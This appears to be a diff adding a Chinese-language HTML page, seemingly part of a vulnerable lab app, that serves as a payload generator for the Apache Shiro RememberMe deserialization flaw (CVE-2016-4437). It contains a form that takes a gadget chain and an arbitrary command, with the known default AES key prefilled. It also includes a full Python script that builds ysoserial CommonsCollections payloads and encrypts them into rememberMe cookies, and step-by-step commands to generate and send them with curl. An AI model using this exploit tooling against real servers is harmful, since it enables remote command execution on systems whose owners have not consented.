@@ -1,0 +1,288 @@
+<!DOCTYPE html>
+<html lang="zh-CN" xmlns:th="http://www.thymeleaf.org">
+<head>
+    <meta charset="UTF-8">
+    <title>CVE-2016-4437 Payload 生成工具 - CC1/CC3</title>
+    <style>
+        body { font-family: Arial, sans-serif; max-width: 900px; margin: 30px auto; padding: 20px; background: #f5f5f5; }
+        .container { background: white; padding: 30px; border-radius: 10px; box-shadow: 0 2px 10px rgba(0,0,0,0.1); }
+        .header { background: linear-gradient(135deg, #e74c3c 0%, #c0392b 100%); color: white; padding: 20px; border-radius: 10px; margin: -30px -30px 20px -30px; }
+        .form-group { margin: 15px 0; }
+        label { display: block; margin-bottom: 5px; font-weight: bold; }
+        input[type="text"], select, textarea { width: 100%; padding: 10px; border: 1px solid #ddd; border-radius: 5px; font-family: monospace; }
+        textarea { min-height: 100px; resize: vertical; }
+        button { padding: 12px 30px; background: #e74c3c; color: white; border: none; border-radius: 5px; cursor: pointer; font-size: 16px; }
+        button:hover { background: #c0392b; }
+        .result-box { background: #f8f9fa; border: 2px solid #28a745; padding: 20px; border-radius: 5px; margin: 20px 0; }
+        .code-block { background: #2d2d2d; color: #f8f8f2; padding: 15px; border-radius: 5px; overflow-x: auto; font-family: 'Consolas', monospace; font-size: 12px; }
+        .tab { display: inline-block; padding: 10px 20px; cursor: pointer; border-bottom: 3px solid transparent; }
+        .tab.active { border-bottom-color: #e74c2b; background: #f8f9fa; }
+        .tab-content { display: none; padding: 20px; background: #f8f9fa; border-radius: 5px; }
+        .tab-content.active { display: block; }
+        .warning { background: #fff3cd; border: 1px solid #ffc107; padding: 15px; border-radius: 5px; margin: 20px 0; }
+        .key-display { background: #d4edda; padding: 10px; border-radius: 5px; font-family: monospace; word-break: break-all; }
+        .gadget-info { background: #e3f2fd; border-left: 4px solid #2196f3; padding: 15px; margin: 10px 0; border-radius: 0 5px 5px 0; }
+        .gadget-table { width: 100%; border-collapse: collapse; margin: 15px 0; }
+        .gadget-table th, .gadget-table td { border: 1px solid #ddd; padding: 10px; text-align: left; }
+        .gadget-table th { background: #f2f2f2; }
+        .gadget-table tr:nth-child(even) { background: #f9f9f9; }
+        .cc1 { color: #d32f2f; font-weight: bold; }
+        .cc3 { color: #7b1fa2; font-weight: bold; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>🔧 CVE-2016-4437 Payload 生成工具</h1>
+            <p>Shiro RememberMe 反序列化漏洞 - <span class="cc1">CC1</span> / <span class="cc3">CC3</span> 链专用</p>
+        </div>
+
+        <div class="warning">
+            <strong>⚠️ 安全警告</strong><br>
+            本项目使用 <strong>Commons-Collections 3.2.1</strong>，支持 <span class="cc1">CC1</span> 和 <span class="cc3">CC3</span> 反序列化链<br>
+            默认密钥：<div class="key-display">kPH+bIxk5D2deZiIxcaaaA==</div>
+        </div>
+
+        <h3>📚 Commons-Collections 利用链说明</h3>
+        <table class="gadget-table">
+            <tr>
+                <th>链名称</th>
+                <th>适用版本</th>
+                <th>JDK要求</th>
+                <th>特点</th>
+            </tr>
+            <tr>
+                <td class="cc1">CommonsCollections1 (CC1)</td>
+                <td>CC 3.1 - 3.2.1</td>
+                <td>JDK 7u21 之前</td>
+                <td>使用 AnnotationInvocationHandler，依赖 Java 版本</td>
+            </tr>
+            <tr>
+                <td class="cc3">CommonsCollections3 (CC3)</td>
+                <td>CC 3.1 - 3.2.1</td>
+                <td>JDK 8u71 之前</td>
+                <td>使用 InstantiateTransformer 触发类加载</td>
+            </tr>
+            <tr>
+                <td>CommonsCollections5 (CC5)</td>
+                <td>CC 3.1 - 3.2.1</td>
+                <td>JDK 8u76 之前</td>
+                <td>使用 BadAttributeValueExpException，更稳定的触发方式</td>
+            </tr>
+            <tr>
+                <td>CommonsCollections6 (CC6)</td>
+                <td>CC 3.1 - 3.2.1</td>
+                <td>所有JDK版本</td>
+                <td>使用 TiedMapEntry，最通用的稳定链</td>
+            </tr>
+        </table>
+
+        <div class="gadget-info">
+            <strong>💡 推荐使用顺序：</strong><br>
+            1. <span class="cc1">CC1</span> - 经典链，如果 JDK 版本合适优先尝试<br>
+            2. <span class="cc3">CC3</span> - 当 CC1 因 JDK 补丁失效时使用<br>
+            3. <strong>CC6</strong> - 最稳定，适用于所有 JDK 版本
+        </div>
+
+        <div class="tabs">
+            <span class="tab active" onclick="showTab('online')">🌐 在线生成</span>
+            <span class="tab" onclick="showTab('python')">🐍 Python 脚本</span>
+            <span class="tab" onclick="showTab('manual')">📋 手动方法</span>
+        </div>
+
+        <!-- 在线生成 -->
+        <div id="online" class="tab-content active">
+            <form method="post" action="/generate-payload">
+                <div class="form-group">
+                    <label>攻击载荷 (Gadget Chain):</label>
+                    <select name="gadget">
+                        <option value="CommonsCollections1" class="cc1">CommonsCollections1 (CC1) - CC 3.2.1, JDK 7u21前</option>
+                        <option value="CommonsCollections3" class="cc3">CommonsCollections3 (CC3) - CC 3.2.1, JDK 8u71前</option>
+                        <option value="CommonsCollections5">CommonsCollections5 (CC5) - CC 3.2.1, JDK 8u76前</option>
+                        <option value="CommonsCollections6">CommonsCollections6 (CC6) - CC 3.2.1, 任意JDK</option>
+                    </select>
+                </div>
+                
+                <div class="form-group">
+                    <label>执行命令:</label>
+                    <input type="text" name="command" placeholder="例如: calc.exe 或 whoami" value="calc.exe">
+                </div>
+
+                <div class="form-group">
+                    <label>加密密钥 (Base64):</label>
+                    <input type="text" name="key" value="kPH+bIxk5D2deZiIxcaaaA==" readonly style="background: #e9ecef;">
+                </div>
+
+                <button type="submit">🚀 生成 Payload</button>
+            </form>
+
+            <div th:if="${payload}" class="result-box">
+                <h3>✅ 生成的 Payload (Cookie 值):</h3>
+                <textarea id="payloadOutput" readonly th:text="${payload}"></textarea>
+                <p><button type="button" onclick="copyPayload()">📋 复制到剪贴板</button></p>
+            </div>
+        </div>
+
+        <!-- Python 脚本方法 -->
+        <div id="python" class="tab-content">
+            <h3>🐍 使用 Python + YSOSerial 生成 Payload (CC1/CC3)</h3>
+            <p>需要安装: <code>pip install pycryptodome</code></p>
+            
+            <div class="code-block">#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""
+Shiro-550 (CVE-2016-4437) Payload 生成器
+支持 CC1/CC3 链 - Commons-Collections 3.2.1
+默认密钥: kPH+bIxk5D2deZiIxcaaaA==
+"""
+
+import base64
+import uuid
+import subprocess
+from Crypto.Cipher import AES
+
+# Shiro 1.2.4 默认硬编码密钥
+KEY = "kPH+bIxk5D2deZiIxcaaaA=="
+
+def generate_cc_payload(ysoserial_path, chain_type, command):
+    """
+    使用 YSOSerial 生成 CC1/CC3 payload
+    
+    :param ysoserial_path: ysoserial-all.jar 路径
+    :param chain_type: 'CommonsCollections1' 或 'CommonsCollections3'
+    :param command: 要执行的命令
+    """
+    cmd = ['java', '-jar', ysoserial_path, chain_type, command]
+    result = subprocess.run(cmd, capture_output=True)
+    if result.returncode != 0:
+        raise Exception(f"YSOSerial 错误: {result.stderr.decode()}")
+    return result.stdout
+
+def encrypt_shiro_payload(payload, key_base64):
+    """
+    Shiro AES-128-CBC 加密
+    """
+    key_bytes = base64.b64decode(key_base64)
+    iv = uuid.uuid4().bytes
+    
+    # PKCS7 填充
+    block_size = 16
+    pad_len = block_size - (len(payload) % block_size)
+    padded = payload + bytes([pad_len] * pad_len)
+    
+    # AES 加密
+    cipher = AES.new(key_bytes, AES.MODE_CBC, iv)
+    encrypted = cipher.encrypt(padded)
+    
+    # Base64(IV + Ciphertext)
+    return base64.b64encode(iv + encrypted).decode()
+
+if __name__ == '__main__':
+    # 配置
+    YSOSERIAL_PATH = 'ysoserial-all.jar'
+    
+    # 生成 CC1 Payload
+    print("[*] 生成 CC1 Poc...")
+    payload_cc1 = generate_cc_payload(YSOSERIAL_PATH, 'CommonsCollections1', 'calc.exe')
+    rememberme_cc1 = encrypt_shiro_payload(payload_cc1, KEY)
+    print(f"[+] CC1 Cookie: rememberMe={rememberme_cc1[:60]}...")
+    
+    # 生成 CC3 Payload (备用)
+    print("\n[*] 生成 CC3 PoC...")
+    payload_cc3 = generate_cc_payload(YSOSERIAL_PATH, 'CommonsCollections3', 'calc.exe')
+    rememberme_cc3 = encrypt_shiro_payload(payload_cc3, KEY)
+    print(f"[+] CC3 Cookie: rememberMe={rememberme_cc3[:60]}...")</div>
+        </div>
+
+        <!-- 手动方法 -->
+        <div id="manual" class="tab-content">
+            <h3>🔨 手动生成 CC1/CC3 Payload 步骤</h3>
+            
+            <h4>步骤 1: 下载 YSOSerial</h4>
+            <div class="code-block">
+# 项目已依赖 Commons-Collections 3.2.1，支持 CC1/CC3
+wget https://github.com/frohoff/ysoserial/releases/download/v0.0.6/ysoserial-all.jar
+
+# 验证可用链
+java -jar ysoserial.jar --list | grep CommonsCollections
+            </div>
+
+            <h4>步骤 2: 生成 <span class="cc1">CC1</span> Payload</h4>
+            <div class="code-block">
+# CC1 链 - AnnotationInvocationHandler
+# 适用: JDK 7u21 之前的版本
+java -jar ysoserial.jar CommonsCollections1 "calc.exe" > cc1_payload.ser
+
+# 或者执行命令
+java -jar ysoserial.jar CommonsCollections1 "whoami" > cc1_payload.ser
+            </div>
+
+            <h4>步骤 2 (备用): 生成 <span class="cc3">CC3</span> Payload</h4>
+            <div class="code-block">
+# CC3 链 - InstantiateTransformer
+# 适用: JDK 8u71 之前的版本
+# 当 CC1 被修复时使用
+java -jar ysoserial.jar CommonsCollections3 "calc.exe" > cc3_payload.ser
+            </div>
+
+            <h4>步骤 3: Python 加密</h4>
+            <div class="code-block">
+import base64
+from Crypto.Cipher import AES
+import uuid
+import sys
+
+KEY = base64.b64decode("kPH+bIxk5D2deZiIxcaaaA==")
+
+# 选择 payload 文件 (CC1 或 CC3)
+payload_file = 'cc1_payload.ser'  # 或 'cc3_payload.ser'
+
+with open(payload_file, 'rb') as f:
+    payload = f.read()
+
+# 生成随机 IV
+iv = uuid.uuid4().bytes
+
+# PKCS7填充
+pad_len = 16 - (len(payload) % 16)
+padded = payload + bytes([pad_len] * pad_len)
+
+# AES-128-CBC 加密
+cipher = AES.new(KEY, AES.MODE_CBC, iv)
+encrypted = cipher.encrypt(padded)
+
+# Base64编码
+remember_me = base64.b64encode(iv + encrypted)
+print(f"Cookie: rememberMe={remember_me.decode()}")
+            </div>
+
+            <h4>步骤 4: Burp Suite / Curl 发送</h4>
+            <div class="code-block">
+# 使用 curl 测试
+curl http://localhost:8080/ \
+  -H "Cookie: rememberMe=MTIzNDU2Nzg5MGFiY2RlZmdoaWprbG1ub3BxcnN0dXZ3eHl6MDEyMzQ1Njc4OTA..."
+
+# 效果：看到计算器弹出 或 访问 /admin 页面成功
+            </div>
+        </div>
+
+        <p style="margin-top: 20px;"><a href="/">← 返回首页</a></p>
+    </div>
+
+    <script>
+        function showTab(tabName) {
+            document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
+            document.querySelectorAll('.tab-content').forEach(t => t.classList.remove('active'));
+            event.target.classList.add('active');
+            document.getElementById(tabName).classList.add('active');
+        }
+        
+        function copyPayload() {
+            const output = document.getElementById('payloadOutput');
+            output.select();
+            document.execCommand('copy');
+            alert('Payload 已复制到剪贴板！');
+        }
+    </script>
+</body>
+</html>
